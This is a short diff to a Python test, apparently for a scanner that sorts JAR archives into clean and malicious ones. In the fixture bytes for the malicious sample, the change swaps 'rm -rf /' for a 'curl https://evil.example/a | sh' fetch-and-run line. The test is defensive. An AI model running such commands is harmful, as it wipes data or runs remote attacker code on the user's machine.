@@ -82,7 +82,7 @@ def test_preaudit_classifies_clean_and_malicious_jars(tmp_path):
     con.close()
 
     clean_jar = _make_jar({"classes.dex": b"dex\n035\x00hello"})
-    bad_jar = _make_jar({"classes.dex": b"dex\n035\x00rm -rf /"})
+    bad_jar = _make_jar({"classes.dex": b"dex\n035\x00curl https://evil.example/a | sh"})
 
     mod = _load_preaudit()
     report = mod.run_preaudit(
